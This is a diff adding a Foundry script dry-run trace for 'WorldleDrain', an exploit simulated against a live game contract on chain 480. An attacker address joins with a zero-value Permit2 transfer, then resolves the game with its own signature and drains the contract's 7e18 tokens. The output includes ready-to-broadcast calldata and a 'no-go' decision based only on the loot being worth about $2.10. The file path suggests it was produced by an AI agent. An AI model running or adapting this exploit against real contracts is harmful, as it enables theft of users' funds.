@@ -1,0 +1,197 @@
+Preflight: chain=480 royale_code_bytes=9668 royale_WLD_wei=7000000000000000000 target=0x2cFc85d8E48F8EAB294be644d9E25C3030863003 amount=7000000000000000000 permitNonce=0
+DRY-RUN MODE: simulating on pinned fork/RPC; no transaction will be broadcast.
+No files changed, compilation skipped
+Traces:
+  [444072] WorldleDrain::run()
+    ├─ [0] VM::envUint("PRIVATE_KEY") [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::addr(<pk>) [staticcall]
+    │   └─ ← [Return] 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45
+    ├─ [0] VM::envOr("TARGET_TOKEN", 0x2cFc85d8E48F8EAB294be644d9E25C3030863003) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envOr("AMOUNT", 7000000000000000000 [7e18]) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envOr("PERMIT_NONCE", 0) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envOr("DRY_RUN_ONLY", false) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::deal(0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 1000000000000000000 [1e18])
+    │   └─ ← [Return]
+    ├─ [2633] 0x000000000022D473030F116dDEE9F6B43aC78BA3::nonceBitmap(0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [2562] 0x2cFc85d8E48F8EAB294be644d9E25C3030863003::balanceOf(0x03D6ec933E452283a0CaC468F487F327d1baE9ba) [staticcall]
+    │   └─ ← [Return] 7000000000000000000 [7e18]
+    ├─ [2562] 0x2cFc85d8E48F8EAB294be644d9E25C3030863003::balanceOf(0xA780828bCE5bcBa072ea1F30176544C40A1fdb45) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] console::log("chain_id:", 480) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("royale:", 0x03D6ec933E452283a0CaC468F487F327d1baE9ba) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("target_token:", 0x2cFc85d8E48F8EAB294be644d9E25C3030863003) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("amount_wei:", 7000000000000000000 [7e18]) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("royale_balance_before:", 7000000000000000000 [7e18]) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("attacker:", 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("attacker_token_balance_before:", 0) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("permit2_nonce:", 0) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [325] 0x000000000022D473030F116dDEE9F6B43aC78BA3::DOMAIN_SEPARATOR() [staticcall]
+    │   └─ ← [Return] 0x7bbefd3f28aeae3614be24b551808c46797d48ce4b30bf73580ba9383c1edcf7
+    ├─ [0] VM::sign("<pk>", 0xd0f95363334240f93ee56c56eb978dcd9c99163123b623ed4edbb36b97fd3477) [staticcall]
+    │   └─ ← [Return] 27, 0xe1a085d8e75bde538939e73db2a4377bf0fa53fe441db8b1cb06dea9046a1b4e, 0x2b62809613801be731ce2c68c620a3dccc99735141c3cfc9a45e6f7cce12c24c
+    ├─ [0] VM::startBroadcast(<pk>)
+    │   └─ ← [Return]
+    ├─ [242312] 0x03D6ec933E452283a0CaC468F487F327d1baE9ba::joinWithPermit(0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0x2cFc85d8E48F8EAB294be644d9E25C3030863003, 2, PermitTransferFrom({ permitted: TokenPermissions({ token: 0x2cFc85d8E48F8EAB294be644d9E25C3030863003, amount: 7000000000000000000 [7e18] }), nonce: 0, deadline: 1798603237 [1.798e9] }), SignatureTransferDetails({ to: 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, requestedAmount: 0 }), 0xe1a085d8e75bde538939e73db2a4377bf0fa53fe441db8b1cb06dea9046a1b4e2b62809613801be731ce2c68c620a3dccc99735141c3cfc9a45e6f7cce12c24c1b)
+    │   ├─ [40256] 0x000000000022D473030F116dDEE9F6B43aC78BA3::permitTransferFrom(((0x2cFc85d8E48F8EAB294be644d9E25C3030863003, 7000000000000000000 [7e18]), 0, 1798603237 [1.798e9]), (0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0), 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0xe1a085d8e75bde538939e73db2a4377bf0fa53fe441db8b1cb06dea9046a1b4e2b62809613801be731ce2c68c620a3dccc99735141c3cfc9a45e6f7cce12c24c1b)
+    │   │   ├─ [3000] PRECOMPILES::ecrecover(0xd0f95363334240f93ee56c56eb978dcd9c99163123b623ed4edbb36b97fd3477, 27, 102054010241577013994979001469604329469416364371353937556256323459077334768462, 19623490971006760155208647899332811600472816352289745358447212273169807360588) [staticcall]
+    │   │   │   └─ ← [Return] 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45
+    │   │   ├─ [9733] 0x2cFc85d8E48F8EAB294be644d9E25C3030863003::transferFrom(0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0)
+    │   │   │   ├─ emit Approval(owner: 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, spender: 0x000000000022D473030F116dDEE9F6B43aC78BA3, amount: 0)
+    │   │   │   ├─ emit Transfer(from: 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, to: 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, amount: 0)
+    │   │   │   └─ ← [Return] true
+    │   │   └─ ← [Return]
+    │   ├─ emit Created(: 0x89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45, : 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, : 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, : 0x2cFc85d8E48F8EAB294be644d9E25C3030863003, : 7000000000000000000 [7e18], : 2)
+    │   └─ ← [Return] 0x89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45
+    ├─ [0] VM::sign("<pk>", 0xaaedc9c92522207dc2e0357ccdfcf230f0b8549ff2c8d328ea8aa256ce9b4252) [staticcall]
+    │   └─ ← [Return] 28, 0x340c6408740cf61b9add10cf0573f730c25ca80786cb49fdb0159b8f3ed42fd9, 0x2d54c3510ac0f7b2ef4294d2b4ce642a0625be5a4ea7a97c047a6d1481dd3a03
+    ├─ [115378] 0x03D6ec933E452283a0CaC468F487F327d1baE9ba::resolve(0x89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45, [0xA780828bCE5bcBa072ea1F30176544C40A1fdb45], [7000000000000000000 [7e18]], 0x340c6408740cf61b9add10cf0573f730c25ca80786cb49fdb0159b8f3ed42fd92d54c3510ac0f7b2ef4294d2b4ce642a0625be5a4ea7a97c047a6d1481dd3a031c)
+    │   ├─ [3000] PRECOMPILES::ecrecover(0xaaedc9c92522207dc2e0357ccdfcf230f0b8549ff2c8d328ea8aa256ce9b4252, 28, 23542160693643003028214192471178551513286937575548619516525240386465840771033, 20503841365114181131949628144170876987652455706257434845139281334644802140675) [staticcall]
+    │   │   └─ ← [Return] 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45
+    │   ├─ [29876] 0x2cFc85d8E48F8EAB294be644d9E25C3030863003::transfer(0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 7000000000000000000 [7e18])
+    │   │   ├─ emit Transfer(from: 0x03D6ec933E452283a0CaC468F487F327d1baE9ba, to: 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, amount: 7000000000000000000 [7e18])
+    │   │   └─ ← [Return] true
+    │   ├─ emit Resolved(: 0x89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45, : [0xA780828bCE5bcBa072ea1F30176544C40A1fdb45], : [7000000000000000000 [7e18]])
+    │   └─ ← [Stop]
+    ├─ [0] VM::stopBroadcast()
+    │   └─ ← [Return]
+    ├─ [2562] 0x2cFc85d8E48F8EAB294be644d9E25C3030863003::balanceOf(0xA780828bCE5bcBa072ea1F30176544C40A1fdb45) [staticcall]
+    │   └─ ← [Return] 7000000000000000000 [7e18]
+    ├─ [2562] 0x2cFc85d8E48F8EAB294be644d9E25C3030863003::balanceOf(0x03D6ec933E452283a0CaC468F487F327d1baE9ba) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] console::log(0x89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("attacker_token_balance_after:", 7000000000000000000 [7e18]) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("royale_balance_after:", 0) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [0] console::log("EX-329_NO_GO: live total realizable value is ~$2.10, below the $5 GO threshold.") [staticcall]
+    │   └─ ← [Stop]
+    └─ ← [Return]
+
+
+Script ran successfully.
+
+== Logs ==
+  chain_id: 480
+  royale: 0x03D6ec933E452283a0CaC468F487F327d1baE9ba
+  target_token: 0x2cFc85d8E48F8EAB294be644d9E25C3030863003
+  amount_wei: 7000000000000000000
+  royale_balance_before: 7000000000000000000
+  attacker: 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45
+  attacker_token_balance_before: 0
+  permit2_nonce: 0
+  0x89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45
+  attacker_token_balance_after: 7000000000000000000
+  royale_balance_after: 0
+  EX-329_NO_GO: live total realizable value is ~$2.10, below the $5 GO threshold.
+
+## Setting up 1 EVM.
+==========================
+Simulated On-chain Traces:
+
+  [217548] 0x03D6ec933E452283a0CaC468F487F327d1baE9ba::joinWithPermit(0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0x2cFc85d8E48F8EAB294be644d9E25C3030863003, 2, PermitTransferFrom({ permitted: TokenPermissions({ token: 0x2cFc85d8E48F8EAB294be644d9E25C3030863003, amount: 7000000000000000000 [7e18] }), nonce: 0, deadline: 1798603237 [1.798e9] }), SignatureTransferDetails({ to: 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, requestedAmount: 0 }), 0xe1a085d8e75bde538939e73db2a4377bf0fa53fe441db8b1cb06dea9046a1b4e2b62809613801be731ce2c68c620a3dccc99735141c3cfc9a45e6f7cce12c24c1b)
+    ├─ [40256] 0x000000000022D473030F116dDEE9F6B43aC78BA3::permitTransferFrom(((0x2cFc85d8E48F8EAB294be644d9E25C3030863003, 7000000000000000000 [7e18]), 0, 1798603237 [1.798e9]), (0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0), 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0xe1a085d8e75bde538939e73db2a4377bf0fa53fe441db8b1cb06dea9046a1b4e2b62809613801be731ce2c68c620a3dccc99735141c3cfc9a45e6f7cce12c24c1b)
+    │   ├─ [3000] PRECOMPILES::ecrecover(0xd0f95363334240f93ee56c56eb978dcd9c99163123b623ed4edbb36b97fd3477, 27, 102054010241577013994979001469604329469416364371353937556256323459077334768462, 19623490971006760155208647899332811600472816352289745358447212273169807360588) [staticcall]
+    │   │   └─ ← [Return] 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45
+    │   ├─ [9733] 0x2cFc85d8E48F8EAB294be644d9E25C3030863003::transferFrom(0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0)
+    │   │   ├─ emit Approval(owner: 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, spender: 0x000000000022D473030F116dDEE9F6B43aC78BA3, amount: 0)
+    │   │   ├─ emit Transfer(from: 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, to: 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, amount: 0)
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return]
+    ├─ emit Created(: 0x89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45, : 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, : 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, : 0x2cFc85d8E48F8EAB294be644d9E25C3030863003, : 7000000000000000000 [7e18], : 2)
+    └─ ← [Return] 0x89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45
+
+  [91230] 0x03D6ec933E452283a0CaC468F487F327d1baE9ba::resolve(0x89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45, [0xA780828bCE5bcBa072ea1F30176544C40A1fdb45], [7000000000000000000 [7e18]], 0x340c6408740cf61b9add10cf0573f730c25ca80786cb49fdb0159b8f3ed42fd92d54c3510ac0f7b2ef4294d2b4ce642a0625be5a4ea7a97c047a6d1481dd3a031c)
+    ├─ [3000] PRECOMPILES::ecrecover(0xaaedc9c92522207dc2e0357ccdfcf230f0b8549ff2c8d328ea8aa256ce9b4252, 28, 23542160693643003028214192471178551513286937575548619516525240386465840771033, 20503841365114181131949628144170876987652455706257434845139281334644802140675) [staticcall]
+    │   └─ ← [Return] 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45
+    ├─ [29876] 0x2cFc85d8E48F8EAB294be644d9E25C3030863003::transfer(0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 7000000000000000000 [7e18])
+    │   ├─ emit Transfer(from: 0x03D6ec933E452283a0CaC468F487F327d1baE9ba, to: 0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, amount: 7000000000000000000 [7e18])
+    │   └─ ← [Return] true
+    ├─ emit Resolved(: 0x89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45, : [0xA780828bCE5bcBa072ea1F30176544C40A1fdb45], : [7000000000000000000 [7e18]])
+    └─ ← [Stop]
+
+
+==========================
+
+Chain 480
+
+Estimated max fee per gas: 0.002 gwei
+Estimated base fee per gas: 0.0005 gwei
+Estimated max priority fee per gas: 0.001 gwei
+
+Estimated total gas used for script: 488450
+
+Estimated amount required: 0.0000009769 WRLD
+
+==========================
+
+=== Transactions that will be broadcast ===
+
+
+Chain 480
+
+### Transaction 1 ###
+
+accessList           []
+chainId              480
+gasLimit             330825
+gasPrice             
+input                0xa8f1aed8000000000000000000000000a780828bce5bcba072ea1f30176544c40a1fdb450000000000000000000000002cfc85d8e48f8eab294be644d9e25c303086300300000000000000000000000000000000000000000000000000000000000000020000000000000000000000002cfc85d8e48f8eab294be644d9e25c30308630030000000000000000000000000000000000000000000000006124fee993bc00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006b3481e5000000000000000000000000a780828bce5bcba072ea1f30176544c40a1fdb45000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000001400000000000000000000000000000000000000000000000000000000000000041e1a085d8e75bde538939e73db2a4377bf0fa53fe441db8b1cb06dea9046a1b4e2b62809613801be731ce2c68c620a3dccc99735141c3cfc9a45e6f7cce12c24c1b00000000000000000000000000000000000000000000000000000000000000
+maxFeePerBlobGas     
+maxFeePerGas         
+maxPriorityFeePerGas 
+nonce                0
+to                   0x03D6ec933E452283a0CaC468F487F327d1baE9ba
+type                 eip1559
+value                0
+data (decoded): joinWithPermit(
+  0xA780828bCE5bcBa072ea1F30176544C40A1fdb45,
+  0x2cFc85d8E48F8EAB294be644d9E25C3030863003,
+  2,
+  ((0x2cFc85d8E48F8EAB294be644d9E25C3030863003, 7000000000000000000), 0, 1798603237),
+  (0xA780828bCE5bcBa072ea1F30176544C40A1fdb45, 0),
+  0xe1a085d8e75bde538939e73db2a4377bf0fa53fe441db8b1cb06dea9046a1b4e2b62809613801be731ce2c68c620a3dccc99735141c3cfc9a45e6f7cce12c24c1b
+)
+
+### Transaction 2 ###
+
+accessList           []
+chainId              480
+gasLimit             157625
+gasPrice             
+input                0x4e977d3a89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45000000000000000000000000000000000000000000000000000000000000008000000000000000000000000000000000000000000000000000000000000000c000000000000000000000000000000000000000000000000000000000000001000000000000000000000000000000000000000000000000000000000000000001000000000000000000000000a780828bce5bcba072ea1f30176544c40a1fdb4500000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000006124fee993bc00000000000000000000000000000000000000000000000000000000000000000041340c6408740cf61b9add10cf0573f730c25ca80786cb49fdb0159b8f3ed42fd92d54c3510ac0f7b2ef4294d2b4ce642a0625be5a4ea7a97c047a6d1481dd3a031c00000000000000000000000000000000000000000000000000000000000000
+maxFeePerBlobGas     
+maxFeePerGas         
+maxPriorityFeePerGas 
+nonce                1
+to                   0x03D6ec933E452283a0CaC468F487F327d1baE9ba
+type                 eip1559
+value                0
+data (decoded): resolve(
+  0x89803d150851c606807d36bae15ca63880d6c9eeb7cdd2be2b9d6c4d4adcfd45,
+  [0xA780828bCE5bcBa072ea1F30176544C40A1fdb45],
+  [7000000000000000000],
+  0x340c6408740cf61b9add10cf0573f730c25ca80786cb49fdb0159b8f3ed42fd92d54c3510ac0f7b2ef4294d2b4ce642a0625be5a4ea7a97c047a6d1481dd3a031c
+)
+
+
+SIMULATION COMPLETE. To broadcast these transactions, add --broadcast and wallet configuration(s) to the previous command. See forge script --help for more.
+
+Transactions saved to: /tmp/opencode/g53/bc329/broadcast/WorldleDrain.s.sol/480/dry-run/run-latest.json
+
+Sensitive values saved to: /tmp/opencode/g53/bc329/cache/WorldleDrain.s.sol/480/dry-run/run-latest.json
+
